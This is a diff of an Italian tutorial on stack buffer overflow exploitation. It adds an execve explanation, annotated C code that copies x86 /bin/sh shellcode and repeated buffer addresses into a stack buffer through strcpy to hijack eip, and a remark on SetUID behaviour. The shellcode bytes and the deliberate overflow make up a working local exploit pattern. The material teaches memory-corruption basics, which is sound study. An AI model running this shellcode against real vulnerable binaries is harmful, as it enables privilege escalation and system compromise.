@@ -148,9 +148,13 @@ A questo punto ci chiediamo cosa vorremmo eseguire. La scelta è una **shell** c
 
 ### main
 Cominciano scrivendo il codice che vogliamo eseguire, una semplice `execve` che lanci una shell:
-```
-metti definizione execve
-```
+> Execve: esegue un programma dato il suo percorso
+> 
+> int execve(const char *pathname,char *const argv[],char *const envp[])
+>
+> - argv[] sono gli argomenti da dare all'eseguibile in pathname
+>
+> - envp[] le variabili d'ambiente
 
 ```
 #include<stdio.h>
@@ -437,24 +441,33 @@ char shellcode[] =
         "\x89\xf3\x8d\x4e\x08\x8d\x56\x0c\xcd\x80\x31\xdb\x89\xd8\x40\xcd"
         "\x80\xe8\xdc\xff\xff\xff/bin/sh";
 
-char large_string[128];
+char large_string[128];                         
 
 void main() {
-  char buffer[96];
+  char buffer[96];                            
   int i;
-  long *long_ptr = (long *) large_string;
+  long *long_ptr = (long *) large_string;     
 
   for (i = 0; i < 32; i++)
-    *(long_ptr + i) = (int) buffer;
+    *(long_ptr + i) = (int) buffer;          /* riempiamo large_string di 128/4 indirizzi tutti uguali:
+                                                sempre lo stesso! quello di buffer */
 
   for (i = 0; i < strlen(shellcode); i++)
-    large_string[i] = shellcode[i];
-
-  strcpy(buffer,large_string);
+    large_string[i] = shellcode[i];          /* riempiamo large_string con lo shellcode
+                                                shellcode è piu corto di large_string
+                                                quindi avremo concatenato DENTRO large_String
+                                                shellcode.indirizzi_ripetuti_di_buffer. */
+  strcpy(buffer,large_string);               /*copiamo large_string dentro buffer, in modo da
+                                               sovrascrivere lo stack fino a eip
+                                               e caricare in eip l'indirizzo del buffer stesso
+                                               in modo che la prossima istruzione sia la buffer[0]
+                                               ovvero proprio la prima istruzione dello shellcode */
 }
 ```
+> **Nota bene**: questo codice (compilato come già detto) nelle versioni moderne di Linux **FUNZIONA** ma se viene configurato il SetUID, se lanciato la shell che spawna sarà sempre lanciata con permessi user e non root: questo perché non viene permesso il SetUID su eseguibili compilati con execstack per motivi di sicurezza.
 
 ## Fase 3: exploit
+Il codice descritto sopra è la simulazione di quello che vorremmo replicare con binari vulnerabili. Sorge quindi una domanda: a che indirizzo inizia lo stack?
 
 ## Metodo alternativo 1:
 
